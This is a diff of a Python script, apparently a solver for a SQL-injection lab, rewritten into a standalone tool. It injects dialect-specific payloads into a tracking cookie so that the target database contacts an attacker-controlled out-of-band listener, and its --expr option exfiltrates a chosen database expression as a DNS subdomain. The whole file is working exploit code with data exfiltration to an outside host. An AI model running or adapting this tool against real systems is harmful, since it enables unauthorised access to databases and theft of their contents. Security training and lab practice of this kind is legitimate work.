@@ -1,30 +1,41 @@
+#!/usr/bin/env python3
 from __future__ import annotations
 
 import argparse
-from typing import Callable
 from urllib.parse import quote
 
 from ..client import Target, base_parser
-from .dialects import CANDIDATES, Dialect
+from . import vectors
+from .dialects import CANDIDATES
 
-Build = Callable[[Dialect], str | None]
 
-
-def arg_parser() -> argparse.ArgumentParser:
+def main() -> None:
     ap = argparse.ArgumentParser(parents=[base_parser()])
     ap.add_argument("listener", help="OOB listener hostname (e.g. Burp Collaborator domain)")
-    return ap
-
-
-def solve(args: argparse.Namespace, build: Build) -> list[str]:
+    ap.add_argument("--path", default="/")
+    ap.add_argument("--cookie", default="TrackingId")
+    ap.add_argument("--expr", help="exfiltrate this expression (omit for interaction only)")
+    args = ap.parse_args()
     fired: list[str] = []
     with Target.from_url(args.url, session=args.session, http2=False) as target:
-        tracking = target.grab_cookie("TrackingId") or "x"
+        inj = target.grab_cookie(args.cookie) or "x"
         for dialect in CANDIDATES:
-            suffix = build(dialect)
+            if args.expr:
+                suffix = dialect.oob_exfil(args.listener, args.expr)
+            else:
+                suffix = dialect.oob(args.listener)
             if suffix is None:
                 continue
-            payload = quote(f"{tracking}' {suffix}", safe="")
-            target.get("/", inject={"TrackingId": payload})
+            payload = quote(vectors.OOB.format(inj=inj, suffix=suffix), safe="")
+            target.get(args.path, inject={args.cookie: payload})
             fired.append(dialect.name)
-    return fired
+    print("fired OOB payload for:", ", ".join(fired) or "(none)")
+    if args.expr:
+        print(f"the value is the subdomain prefixed to {args.listener} in the DNS interaction")
+        print(f"(e.g. <VALUE>.{args.listener})")
+    else:
+        print(f"check {args.listener} for a DNS/HTTP interaction")
+
+
+if __name__ == "__main__":
+    main()
